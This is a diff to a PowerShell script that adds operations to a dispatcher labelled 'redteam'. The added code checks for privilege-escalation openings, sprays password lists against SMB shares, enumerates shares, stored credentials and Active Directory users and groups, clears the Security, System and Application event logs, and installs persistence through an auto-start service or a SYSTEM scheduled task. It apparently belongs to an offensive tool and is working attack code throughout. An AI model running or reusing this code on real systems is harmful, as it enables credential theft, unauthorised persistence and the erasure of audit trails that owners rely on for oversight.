@@ -686,6 +686,67 @@ Start-Process -FilePath `$bin$argPart
             'arp' {
                 return @{ op = 'arp'; output = ((arp -a) -join "`n") }
             }
+            'privcheck' {
+                $who = @((whoami /priv 2>$null) -join "`n")
+                $grp = @((whoami /groups 2>$null) -join "`n")
+                $ai = $null
+                try { $ai = (Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer' -ErrorAction SilentlyContinue).AlwaysInstallElevated } catch { }
+                $unq = @()
+                try { $unq = @(Get-CimInstance Win32_Service | Where-Object { $_.PathName -and $_.PathName -notmatch '^"' -and $_.PathName -match ' ' } | ForEach-Object { @{ name = $_.Name; path = $_.PathName; state = $_.State; start = $_.StartMode } }) } catch { }
+                $seimp = ($who -join "`n") -match 'SeImpersonatePrivilege' -and ($who -join "`n") -match 'SeImpersonatePrivilege[^\n]*Enabled'
+                return @{ op = 'privcheck'; whoami_priv = $who; groups = $grp; always_install_elevated = $ai; unquoted_services = $unq; has_seimpersonate = [bool]$seimp }
+            }
+            'spray' {
+                $h = [string]$Params.host
+                $users = @(([string]$Params.users) -split ',' | ForEach-Object { $_.Trim() } | Where-Object { $_ })
+                $pwds = @(([string]$Params.passwords) -split ',' | ForEach-Object { $_.Trim() } | Where-Object { $_ })
+                $delay = if ($Params.delay) { [int]$Params.delay } else { 200 }
+                $hits = @(); $tries = 0
+                foreach ($u in $users) {
+                    foreach ($pw in $pwds) {
+                        $tries++
+                        $o = & net use "\\$h\IPC$" $pw "/user:$u" 2>&1
+                        if ($LASTEXITCODE -eq 0) { $hits += @{ user = $u; password = $pw }; & net use "\\$h\IPC$" /delete 2>$null | Out-Null }
+                        Start-Sleep -Milliseconds $delay
+                    }
+                }
+                return @{ op = 'spray'; host = $h; tried = $tries; hits = $hits }
+            }
+            'smb_enum' {
+                return @{ op = 'smb_enum'; shares = @((net share 2>$null) -join "`n"); sessions = @((net session 2>$null) -join "`n"); view = @((net view 2>$null) -join "`n") }
+            }
+            'clean_logs' {
+                $ls = @('Security', 'System', 'Application')
+                foreach ($l in $ls) { & wevtutil cl $l 2>$null }
+                return @{ op = 'clean_logs'; cleared = $ls }
+            }
+            'service_persist' {
+                $sub = if ($Params.sub) { ([string]$Params.sub).ToLower() } else { 'get' }
+                $name = [string]$Params.name
+                $bin = [string]$Params.value
+                if ($sub -eq 'add') { & sc.exe create $name "binPath=$bin" "start=auto"; & sc.exe start $name; return @{ op = 'service_persist'; added = $name } }
+                if ($sub -eq 'remove') { & sc.exe stop $name 2>$null | Out-Null; & sc.exe delete $name 2>$null | Out-Null; return @{ op = 'service_persist'; removed = $name } }
+                return @{ op = 'service_persist'; out = @((& sc.exe query $name 2>$null) -join "`n") }
+            }
+            'sched_persist' {
+                $sub = if ($Params.sub) { ([string]$Params.sub).ToLower() } else { 'get' }
+                $name = [string]$Params.name
+                $cmdv = [string]$Params.command
+                if ($sub -eq 'add') { & schtasks.exe /Create /F /SC ONLOGON /TN $name /TR $cmdv /RU SYSTEM | Out-Null; return @{ op = 'sched_persist'; added = $name } }
+                if ($sub -eq 'remove') { & schtasks.exe /Delete /F /TN $name 2>$null | Out-Null; return @{ op = 'sched_persist'; removed = $name } }
+                return @{ op = 'sched_persist'; query = @((& schtasks.exe /Query /TN $name 2>$null) -join "`n") }
+            }
+            'cmdkey' {
+                return @{ op = 'cmdkey'; out = @((cmdkey /list) -join "`n") }
+            }
+            'ad_enum' {
+                $dom = (Get-CimInstance Win32_ComputerSystem -ErrorAction SilentlyContinue).Domain
+                $r = @{ op = 'ad_enum'; domain = $dom }
+                try { $r.dc = @((nltest /dsgetdc:$dom 2>$null) -join "`n") } catch { $r.dc = '' }
+                try { $r.users = @((net user /domain 2>$null) -join "`n") } catch { $r.users = '' }
+                try { $r.groups = @((net group /domain 2>$null) -join "`n") } catch { $r.groups = '' }
+                return $r
+            }
             default { throw "redteam op khong ho tro: $op" }
         }
     }
